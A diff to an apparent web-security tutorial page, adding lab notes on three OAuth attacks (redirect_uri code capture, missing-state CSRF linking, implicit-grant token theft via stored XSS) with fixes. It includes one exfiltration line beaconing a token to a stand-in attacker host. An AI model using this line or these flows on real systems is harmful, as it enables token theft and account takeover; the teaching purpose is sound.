@@ -59,7 +59,7 @@
       "kind": "tutorial"
     }
   ],
-  "lastReviewed": "2026-12-05"
+  "lastReviewed": "2026-12-06"
 }
 ---
 ## In plain words
@@ -183,6 +183,36 @@ Drill these in the [Chaining playbook](../chaining/).
 3. What is the `state` parameter for?
 4. Why is using OAuth for authentication risky without OpenID Connect?
 5. How does a harmless open redirect become account takeover via OAuth?
+
+## WEB1 lab notes: three OAuth exploitation scenarios
+
+Three distinct OAuth weaknesses, each traced through a lab-style attack flow, cover almost everything a WEB1-style assessment checks for in an OAuth integration:
+
+| # | Scenario | Root cause | What's actually stolen/abused |
+|---|---|---|---|
+| 1 | Authorization-code theft via `redirect_uri` manipulation | Weak/loose `redirect_uri` validation (substring or wildcard match instead of exact) | The authorization code, redirected to an attacker-controlled callback |
+| 2 | OAuth login CSRF / account-linking CSRF | Missing or unvalidated `state` parameter | The victim's authenticated session, used to process the *attacker's own* authorization code |
+| 3 | Implicit-grant token theft via stored XSS | Access token returned in the URL fragment (`response_type=token`) + a stored XSS sink elsewhere in the app | The bearer access token itself, exfiltrated by injected JavaScript |
+
+### Scenario 1: redirect_uri manipulation → code capture
+
+If the authorization server accepts anything that merely "looks like" the registered callback — an untrusted subdomain, a substring match, or any unregistered URI at all — an attacker crafts an authorization request pointing `redirect_uri` at a host they control. When the victim authenticates and approves, the authorization server's redirect carries the one-time authorization code straight to the attacker's page, where a few lines of JavaScript read it off `window.location.search` and exfiltrate it. Capturing the code is not automatically game over: a short-lived, single-use code bound to a specific registered `redirect_uri` and protected by PKCE forces the attacker to also hold the original `code_verifier` before they can redeem it — which is exactly why exact-match redirect validation and PKCE are described as complementary, not redundant, defences.
+
+### Scenario 2: missing state → CSRF-driven account linking
+
+This one is easy to misread as "the attacker steals the victim's code" — it's the opposite. The attacker authenticates as *themselves*, obtains *their own* valid authorization code, and then tricks the victim's browser (already logged into the client app) into visiting a crafted callback URL carrying that code. If the client never generated or never validates a `state` value, it has no way to tell that this authorization response wasn't the one it originally requested for this session — so it processes the attacker's code using the victim's authenticated session, potentially linking the attacker's external OAuth identity to the victim's account. The giveaway during testing is simple: does the authorization request even include a `state` parameter, and if it does, is the returned value actually checked against anything stored server-side?
+
+### Scenario 3: implicit grant + stored XSS → bearer token theft
+
+`response_type=token` (the implicit grant) returns the access token directly in the URL fragment rather than as an exchangeable code. The fragment never reaches the server, but it's fully readable by any JavaScript running on that page via `window.location.hash`. If the same application has an unrelated stored-XSS flaw — user-submitted content echoed back without output encoding — an attacker's stored payload runs in the victim's browser on the callback page, parses the fragment, and ships the bearer token to an attacker-controlled endpoint with an `Image` beacon (`new Image().src = "https://attacker/steal?token=" + token`, no CORS or same-origin restriction applies to a simple GET like this). The two bugs are individually survivable; combined, the fragment-exposed token and the stored XSS sink complete a full token-theft chain.
+
+| Scenario | The one fix that closes it |
+|---|---|
+| redirect_uri manipulation | Exact-match registered redirect URIs; no substring/wildcard matching |
+| Missing-state CSRF | Generate, session-bind, and validate a random `state` on every authorization round-trip |
+| Implicit grant + XSS | Retire the implicit grant for authorization-code + PKCE; fix the output-encoding bug independently |
+
+**Overall lesson:** none of these three bugs lives in OAuth's cryptography — each is a validation step (redirect destination, request/response binding, token exposure surface) that the spec makes optional-looking but that a secure implementation cannot actually skip.
 
 ## Revision questions
 
